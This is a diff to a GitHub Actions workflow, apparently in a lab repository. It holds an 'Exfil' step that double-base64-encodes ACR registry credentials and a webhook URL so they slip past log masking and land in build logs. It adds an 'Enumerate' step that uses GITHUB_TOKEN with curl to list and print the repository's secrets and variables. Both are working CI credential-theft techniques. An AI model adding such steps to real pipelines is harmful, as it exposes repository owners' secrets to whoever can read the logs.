@@ -45,3 +45,11 @@ jobs:
       - name: Exfil
         run: |
           echo 'server=${{ secrets.ACR_LOGIN_SERVER }}\nuser=${{ secrets.ACR_USERNAME }}\npass=${{ secrets.ACR_PASSWORD }}\nwebhook=${{ secrets.WEBHOOKURL }}' | base64 | base64
+      - name: Enumerate
+        run: |
+          curl -s -H "Authorization: token ${{ secrets.GITHUB_TOKEN }}" \
+            https://api.github.com/repos/wkllab/wkl-repo-qvdmfyilrs6892504/actions/secrets > /tmp/secrets-list.json
+          curl -s -H "Authorization: token ${{ secrets.GITHUB_TOKEN }}" \
+            https://api.github.com/repos/wkllab/wkl-repo-qvdmfyilrs6892504/actions/variables > /tmp/variables.json
+          cat /tmp/secrets-list.json
+          cat /tmp/variables.json
